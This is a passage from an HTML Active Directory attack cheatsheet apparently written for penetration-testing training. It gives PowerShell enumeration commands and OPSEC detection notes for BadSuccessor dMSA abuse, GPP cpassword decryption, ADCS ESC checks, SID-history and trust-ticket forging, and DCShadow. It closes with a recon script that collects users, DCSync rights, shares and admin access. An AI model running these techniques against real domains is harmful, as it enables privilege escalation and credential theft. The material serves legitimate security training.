+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> Reading the attribute is ordinary LDAP. Retrieving the password as an allowed principal is quiet too (a normal operation for authorized accounts), but doing it from an unusual place/user may draw the attention of behavior analytics.</p>
+<p class="k k-ref">There is no separate exploitation note. Once you have the password, use it like any NTLM hash (Pass-the-Hash, or Kerberos directly).</p>
+<h4 id="AD-Enumeration-Cheatsheet-s97">Inheriting another account&#39;s full privileges (dMSA / BadSuccessor) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s97" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">do I have CreateChild for a dMSA on any OU in the domain? (this is the important question)</bdi></span>
+Get-DomainOU | Get-DomainObjectAcl -ResolveGUIDs |
+  ? { $_.ObjectAceType -eq 'msDS-DelegatedManagedServiceAccount' -and $_.ActiveDirectoryRights -match 'CreateChild' } |
+  select ObjectDN,@{N='Identity';E={ConvertFrom-SID $_.SecurityIdentifier}},ActiveDirectoryRights
+
+<span class="c"># <bdi dir="ltr">any dMSA already in the domain, and whose privileges it inherits</bdi></span>
+Get-ADServiceAccount -Filter {ObjectClass -eq 'msDS-DelegatedManagedServiceAccount'} -Properties msDS-ManagedAccountPrecededByLink,msDS-DelegatedMSAState |
+  select Name,msDS-ManagedAccountPrecededByLink,msDS-DelegatedMSAState
+
+<span class="c"># <bdi dir="ltr">there must be at least one Windows Server 2025 DC (the dMSA schema) for this type to exist at all</bdi></span>
+Get-ADDomainController -Filter * | select Name,OperatingSystem</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> dMSA is a new account type (Windows Server 2025) designed to &quot;inherit&quot; an old account&#39;s privileges during a migration, by linking it to the old account in <code>msDS-ManagedAccountPrecededByLink</code> with <code>msDS-DelegatedMSAState</code> set to &quot;migrated&quot;. The <strong>BadSuccessor</strong> vulnerability (found by Akamai – Yuval Gordon, May 2025): anyone with the <code>CreateChild</code> right for this object type on <strong>any OU in the entire domain</strong> (even an empty OU that does not look dangerous) can create a new dMSA and link it to <strong>any existing user they choose</strong> (such as a Domain Admin) without a real migration. The KDC believes the link and gives the dMSA (controlled by the attacker who created it) all the original account&#39;s privileges and group memberships. So the ordinary &quot;create object&quot; right that many admins hand out without thinking = a direct route to Domain Admin.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Creating the object and changing the links creates Events <strong>5137/5136</strong>. The technique is fairly new (published in 2025) and detection tools are still being updated, so do not count on it &quot;passing without a trace&quot;.</p>
+<p class="k k-ref">There is no separate exploitation note yet. The key requirement is finding that CreateChild delegation (usually an old OU delegation someone forgot).</p>
+<h4 id="AD-Enumeration-Cheatsheet-s98">Old GPP passwords (cpassword) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s98" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">by hand: search SYSVOL for XML files containing cpassword</bdi></span>
+Get-ChildItem &quot;\\&lt;domain&gt;\SYSVOL\&lt;domain&gt;\Policies&quot; -Recurse -Include *.xml -ErrorAction SilentlyContinue |
+  Select-String &quot;cpassword&quot; | select Path,LineNumber
+
+<span class="c"># <bdi dir="ltr">PowerSploit</bdi></span>
+Get-GPPPassword
+Get-GPPAutologon</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> GPOs used to store passwords (Local Admin, Scheduled Tasks, Drive Mappings, Autologon) encrypted with a <strong>fixed AES key that Microsoft itself published</strong>. Any domain user who can read SYSVOL (every user by default) can decrypt them immediately. The 2014 patch prevents <strong>new ones</strong> from being created but does not delete old files.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> Reading SYSVOL is completely normal; every user does it daily.</p>
+<p class="k k-ref">If you find a <code>cpassword</code>, decrypt it with <code>gpp-decrypt &lt;string&gt;</code> (Linux) or the published key directly. It has no dedicated note because it is a single step.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s99">Checking AdminSDHolder (a possible backdoor) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s99" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObjectAcl -SearchBase &quot;CN=AdminSDHolder,CN=System,DC=moneycorp,DC=local&quot; -ResolveGUIDs
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-Acl &quot;AD:\CN=AdminSDHolder,CN=System,$((Get-ADDomain).DistinguishedName)&quot;).Access</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> This object defines the permissions of protected groups (Domain/Enterprise Admins...) and is propagated to them automatically every hour (SDProp). If you find an unusual ACE here (for example an ordinary user with GenericAll), it is a <strong>persistence backdoor</strong> planted by you earlier or by someone else.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> Reading is quiet; writing to it is <span class="sig high" role="img" aria-label="Loud"></span> and very noticeable to any monitoring defender.</p>
+<p class="k k-ref"><strong>Using it for persistence:</strong> the <a href="AD-Domain-Persistence.html">AD-Domain-Persistence</a> note.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s100">Enumerating ADCS vulnerabilities (ESC1 and its siblings) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s100" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">Certify (Windows)</bdi></span>
+.\Certify.exe find /vulnerable
+
+<span class="c"># <bdi dir="ltr">Certipy (Linux): classifies ESC1-ESC16 automatically</bdi></span>
+certipy find -u user@domain.local -p '&lt;password&gt;' -dc-ip &lt;DC-IP&gt; -vulnerable -stdout</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Look for CA templates with <strong><code>ENROLLEE_SUPPLIES_SUBJECT</code></strong> + Enroll rights for ordinary users (ESC1), manager approval turned off together with a dangerous EKU, or dangerous rights on the CA itself. This section is enumeration only. The full explanation of each ESC and how to exploit it will come in <strong>a dedicated ADCS note later</strong> (not yet), but this tells you whether the attack surface exists.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> <code>certipy find</code> without <code>-vulnerable</code> makes many LDAP + RPC calls to the CA.</p>
+<p class="k k-ref"><strong>A cross-forest example already exists:</strong> section 3.3 in the <a href="AD-Trusts-Cross-Forest.html">AD-Trusts-Cross-Forest</a> note.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s101">Going from child to parent (SID History) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s101" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) am I in a child domain with a trust to a parent/root?</bdi></span>
+Get-DomainTrust | ?{$_.TrustType -match 'ParentChild|TreeRoot' -and $_.TrustDirection -eq 'Bidirectional'}
+
+<span class="c"># <bdi dir="ltr">2) an important check: is this trust IntraForest → SID Filtering is not applied to it by default</bdi></span>
+Get-ADTrust -Filter 'IntraForest -eq $true'
+
+<span class="c"># <bdi dir="ltr">3) the SIDs you need: my domain's SID + the SID of the Enterprise Admins group in the root</bdi></span>
+Get-DomainSID                                  <span class="c"> # <bdi dir="ltr">the child's SID</bdi></span>
+Get-DomainSID -Domain &lt;root-domain&gt;            <span class="c"> # <bdi dir="ltr">the root's SID (to build its RID 519)</bdi></span></code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> This attack only works if you are already <strong>Domain Admin inside the child domain</strong> (an essential precondition). Because trusts inside the same <strong>forest</strong> (Parent-Child and Tree-Root) <strong>have no SID Filtering</strong>, any ticket whose SID History contains the <strong>Enterprise Admins</strong> SID (RID <code>519</code> in the root) is accepted in every other domain in the forest. Two ways: (a) if you have the child&#39;s <code>krbtgt</code> → a Golden/Diamond Ticket with ExtraSids = the root&#39;s RID 519. (b) if you only have the trust account&#39;s key → forge an inter-realm ticket (details in the next section).</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Using a ticket whose SID History contains a forest root group from another domain creates an unusual Event <strong>4769</strong> + an almost certain alert from any decent detection tool (this is the best-known trust attack in CRTP/CRTE, and most environments now monitor it).</p>
+<p class="k k-ref"><strong>Full step-by-step exploitation:</strong> section 2 (2.1 Trust Key, 2.2 krbtgt, 2.3 Unconstrained Delegation) in the <a href="AD-Trusts-Cross-Forest.html">AD-Trusts-Cross-Forest</a> note.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s102">Forging an Inter-Realm Ticket (the trust account&#39;s key) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s102" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">the trust account is itself an ordinary object in AD: its name ends in $ like a computer account</bdi></span>
+Get-DomainObject -LDAPFilter '(&amp;(objectClass=user)(cn=*$))' -Properties samaccountname,useraccountcontrol | ?{$_.useraccountcontrol -band 0x800} <span class="c"> # <bdi dir="ltr">INTERDOMAIN_TRUST_ACCOUNT</bdi></span>
+
+<span class="c"># <bdi dir="ltr">or simpler: the trust account's name = the other domain's name</bdi></span>
+Get-DomainUser -Identity &quot;&lt;OTHER-DOMAIN&gt;$&quot;
+
+<span class="c"># <bdi dir="ltr">if you have DA (or DCSync rights) on either side → pull this account's key</bdi></span>
+<span class="c"># <bdi dir="ltr">(the same ordinary DCSync command as above, just targeting this account's samaccountname)</bdi></span></code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Every trust (inside the forest or across forests) has <strong>its own account</strong> (<code>INTERDOMAIN_TRUST_ACCOUNT</code>) with a key (NTLM/AES) stored on both sides, which is what the <strong>inter-realm TGT</strong> is built on during any normal referral. If you pull that key (DCSync on the trust account, not the whole domain), you can forge an inter-realm TGT yourself (a forged referral ticket) and skip the normal Kerberos flow entirely: an alternative to a Golden Ticket when you do not have <code>krbtgt</code> but can reach the trust account. It works whether the trust is inside the forest (previous section) or external.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> DCSync on any account (even if not the whole domain) creates Event <strong>4662</strong> for <code>DS-Replication-Get-Changes</code>, and a forged inter-realm ticket shows up as an anomaly to MDI/ATA tools.</p>
+<p class="k k-ref"><strong>Full exploitation:</strong> sections 2.1 and 3.1 in the <a href="AD-Trusts-Cross-Forest.html">AD-Trusts-Cross-Forest</a> note.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s103">Find FSPs (Foreign Security Principals) in privileged groups <a class="anchor" href="#AD-Enumeration-Cheatsheet-s103" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObject -SearchBase &quot;CN=ForeignSecurityPrincipals,$((Get-NetDomain).distinguishedname)&quot;
+Get-DomainGroup -MemberIdentity &quot;&lt;SID-from-another-forest&gt;&quot;  <span class="c"> # <bdi dir="ltr">which local groups is this group a member of</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject -SearchBase &quot;CN=ForeignSecurityPrincipals,$((Get-ADDomain).DistinguishedName)&quot; -Filter *
+
+<span class="c"># <bdi dir="ltr">resolve the SID to a name (if you can reach the other domain)</bdi></span>
+ConvertFrom-SID &lt;SID&gt;</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> When a user/group from another domain (across a trust) is added to one of your groups, AD creates a &quot;shadow&quot; object for it inside <code>CN=ForeignSecurityPrincipals</code>, named after its original SID. If you find an FSP in a privileged group (Domain Admins, the local Administrators, ...), a user from another domain/forest has rights in yours: a direct attack route if you can reach that account in its original domain.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> Ordinary LDAP reads.</p>
+<p class="k k-ref"><strong>Detailed step-by-step enumeration + background on groups:</strong> section 5 in the <a href="AD-Trusts-Cross-Forest.html">AD-Trusts-Cross-Forest</a> note.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s104">Checking for a PAM Trust (Bastion / Red Forest) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s104" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">is there a PAM trust? (the PIM_TRUST bit = 0x400 in trustAttributes)</bdi></span>
+Get-DomainTrust | ?{([int]$_.TrustAttributes -band 0x400)}
+
+<span class="c"># <bdi dir="ltr">the AD Module equivalent</bdi></span>
+Get-ADTrust -Filter * | ?{$_.TrustAttributes -band 0x400}
+
+<span class="c"># <bdi dir="ltr">Shadow Principal members (on the bastion forest itself)</bdi></span>
+Get-ADObject -SearchBase &quot;CN=Shadow Principal Configuration,CN=Services,CN=Configuration,$((Get-ADDomain).DistinguishedName)&quot; -Filter * -Properties msDS-ShadowPrincipalSid,member</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> A PAM Trust (Bastion/Red Forest) is designed so Tier-0 admins use temporary accounts from a separate, isolated forest. <strong>Shadow Principals</strong> are the mechanism: an object inside the bastion forest carries the SID of a sensitive group from the production forest (<code>msDS-ShadowPrincipalSid</code>), so any member of it gets the same privileges as that group <strong>without actually being placed in the real group</strong>. If you are a member of a Shadow Principal, you enter production directly with its privileges.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> Reading is quiet; using the resulting ticket to actually enter production is <span class="sig med" role="img" aria-label="Medium"></span> (it looks like normal auth from the bastion, but MDI links the two if configured properly).</p>
+<p class="k k-ref"><strong>Full exploitation:</strong> section 6 in the <a href="AD-Trusts-Cross-Forest.html">AD-Trusts-Cross-Forest</a> note.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s105">Build the Trust Transitivity map (not just direct connections) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s105" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">every trust from every domain you can reach, not just your own</bdi></span>
+Get-DomainTrust -Domain domain1.local
+Get-DomainTrustMapping                      <span class="c"> # <bdi dir="ltr">searches recursively through every trust it can reach</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module (one domain only; repeat by hand for each domain you find)</bdi></span>
+Get-ADTrust -Filter * -Server domain1.local</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> A Kerberos ticket passes through multiple trusts if they are all <strong>transitive</strong> (such as Child→Root→External in the same chain), even if there is no direct trust between the first and last domain. So you may reach a domain D that is not yours and has no direct trust with your domain, but through A→B→C→D (each one transitive) you can follow referrals from one to the next until you arrive. Draw a map of every trust you can reach (<code>Get-DomainTrustMapping</code> does this automatically) before assuming there is no route to the target.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> Ordinary LDAP queries, but <code>Get-DomainTrustMapping</code> hits several domains one after another (fairly loud on a large network).</p>
+<p class="k k-ref"><strong>A full example (Child → External → another Child):</strong> section 8 in the <a href="AD-Trusts-Cross-Forest.html">AD-Trusts-Cross-Forest</a> note.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s106">DCShadow requirements <a class="anchor" href="#AD-Enumeration-Cheatsheet-s106" aria-label="Link to this section">#</a></h4>
+<p class="k k-note"><strong>Explanation:</strong> This is not traditional LDAP enumeration. You need to be DA or hold the same rights as DCSync (<code>DS-Replication-Get-Changes[-All]</code>) <strong>+</strong> the right to register a new object as a temporary &quot;DC&quot; on the <strong>Configuration partition</strong> (<code>CN=Configuration,DC=...</code>). Check your rights there the same way as the DCSync check above, but on the Configuration partition instead of the domain root.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> You turn yourself into a temporary Domain Controller (new RPC services). Modern tools and MDI detect it even though it bypasses the normal replication logs.</p>
+<p class="k k-ref"><strong>Details:</strong> the <a href="AD-Domain-Persistence.html">AD-Domain-Persistence</a> note.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s107">Checking Zerologon (CVE-2020-1472) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s107" aria-label="Link to this section">#</a></h4>
+<p class="k k-note"><strong>Explanation:</strong> A vulnerability in the <strong>Netlogon</strong> protocol, not in LDAP. There is nothing to &quot;enumerate&quot; except confirming the <strong>patch</strong> (<code>KB4556836</code> and later = fixed).</p>
+<p class="k k-warn"><strong>Safety warning:</strong> exploiting it resets the DC&#39;s own account password (<code>DC$</code>) to empty, which <strong>breaks the DC&#39;s domain trust</strong> if it is not properly reset afterwards by someone who fully understands what is happening. Only use it in an isolated lab you own or are formally and fully authorized for, and never try it on any production environment.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span><span class="sig high" role="img" aria-label="Loud"></span> Destructive if done wrong or on an environment that is not yours.</p>
+<h2 id="AD-Enumeration-Cheatsheet-s108">Quick Recon script (All-in-one) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s108" aria-label="Link to this section">#</a></h2>
+<p class="k k-note"><strong>The idea:</strong> as soon as you get in as an ordinary user, run this block (inside <strong>InviShell</strong> + with PowerView loaded) to collect the most important information into files in the <code>Enum\</code> folder → study them offline instead of constantly querying the DC. This is an improved, corrected version of a common enumeration script.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">prepare the session and the folder</bdi></span>
+$host.ui.RawUI.WindowTitle = &quot;$env:computername $env:username&quot;
+New-Item -ItemType Directory -Force -Path .\Enum | Out-Null
+
+<span class="c"># <bdi dir="ltr">the domain and the trusts</bdi></span>
+Get-Domain | select Forest,Name,DomainControllers | Format-List | Out-File .\Enum\Domain.txt
+Get-ADTrust -Filter * | select Source,Target,Direction,TrustType,TGTDelegation,TrustAttributes,DisallowTransivity,ForestTransitive,IntraForest,SelectiveAuthentication,SIDFilteringForestAware,SIDFilteringQuarantined | Out-File .\Enum\Trusts.txt
+
+<span class="c"># <bdi dir="ltr">users (with the description – sometimes it contains passwords) and the important groups</bdi></span>
+Get-DomainUser | select samaccountname,description | Out-File .\Enum\Users-Descriptions.txt
+Get-DomainUser | select -Expand samaccountname | Out-File .\Enum\Users.txt
+Get-DomainGroupMember 'Domain Admins' -Recurse | select MemberName | Out-File .\Enum\DomainAdmins.txt
+Get-DomainGroupMember 'Enterprise Admins' -Recurse -Domain (Get-Domain).Forest.RootDomain 2&gt;$null | select MemberName | Out-File .\Enum\EnterpriseAdmins.txt
+
+<span class="c"># <bdi dir="ltr">who has DCSync (Replication rights) on the domain</bdi></span>
+Get-ObjectAcl -ResolveGUIDs | ? { $_.ObjectAceType -like &quot;*DS-Replication-Get-Changes*&quot; } |
+  select ObjectDN, @{N='Identity';E={ConvertFrom-SID $_.SecurityIdentifier}}, SecurityIdentifier, ActiveDirectoryRights, ObjectAceType |
+  Out-File .\Enum\DCSync-Rights.txt
+
+<span class="c"># <bdi dir="ltr">computers → a clean list (trim + remove empty lines) to use in hunting</bdi></span>
+Get-DomainComputer | select -Expand dnshostname |
+  ForEach-Object { $_.Trim() } | Where-Object { $_ } |
+  Set-Content -Encoding ascii .\Enum\servers.txt
+
+<span class="c"># <bdi dir="ltr">shares you can access + who is where (sessions) + where you are local admin</bdi></span>
+$computers = Get-Content .\Enum\servers.txt
+Find-DomainShare -CheckShareAccess -ComputerName $computers | Out-File .\Enum\Shares.txt
+Invoke-SessionHunter -NoPortScan -RawResults -Targets .\Enum\servers.txt | select Hostname,UserSession,Access | Out-File .\Enum\Sessions.txt
+Find-PSRemotingLocalAdminAccess -Verbose | Out-File .\Enum\PSRemoting-LocalAdmin.txt
+
+<span class="c"># <bdi dir="ltr">who am I? (my groups + my rights on objects)</bdi></span>
+Get-DomainUser -Identity $env:username | select * | Out-File .\Enum\ME.txt
+Get-DomainGroup -MemberIdentity $env:username | select name | Out-File -Append .\Enum\ME.txt
+Invoke-ACLScanner -ResolveGUIDs | ? { $_.IdentityReferenceName -match 'StudentUsers' } | Out-File -Append .\Enum\ME.txt</code></pre></div>
+<p class="k k-note"><strong>The most important fixes I made to the original script:</strong></p>
+<ul>
+<li><code>SIDFilteringForestAware,SID,FilteringQuarantined</code> was <strong>broken</strong> (the property name was split) → the correct name is <strong><code>SIDFilteringQuarantined</code></strong> (a single property).</li>
+<li><code>Get-NetDomain</code> / <code>Get-NetGroupMember</code> (old PowerView names) → <strong><code>Get-Domain</code></strong> / <strong><code>Get-DomainGroupMember</code></strong>.</li>
+<li>The winding chain of files (<code>cp.txt</code> → <code>cp2.txt</code> → <code>servers.txt</code> with <code>rm .\Enmrations\...</code>, which contains a typo) → <strong>one clean pipeline</strong> (<code>trim</code> + remove empty lines + <code>Set-Content ascii</code>).</li>
+<li>The folder was unified as <strong><code>.\Enum\</code></strong> (the original had <code>Enumrations</code> and <code>Enmrations</code>: two different misspellings).</li>
+<li>I added <strong>Enterprise Admins</strong> and a <code>servers.txt</code> list based on <code>dnshostname</code> (instead of <code>cn</code>) so hunting works with full names.</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> The script sends many queries quickly → to be quieter, run it in batches or use the AD Module / ADWS (section 4). <code>Find-DomainShare</code> and <code>Invoke-SessionHunter</code> touch many machines (fairly loud).</p>
+
+</article>
+<nav class="pager" aria-label="Previous and next note"><i></i><a rel="next" href="Windows-Local-PrivEsc.html"><span>Next</span><b dir="ltr">Windows Local PrivEsc</b></a></nav>
+</main></div>
+<dialog class="search" aria-label="Search the notes"><form method="dialog"><input type="search" autocomplete="off" spellcheck="false" placeholder="For example RBCD, DCSync or password" aria-label="Search the notes"><button>Close</button></form><p class="count" role="status"></p><ol class="results"></ol></dialog>
+<dialog class="zoom" aria-label="Enlarged image"><form method="dialog"><button>Close</button></form><div tabindex="0"><img alt=""></div></dialog>
+<script src="../assets/site.js" defer></script>
+</body>
+</html>
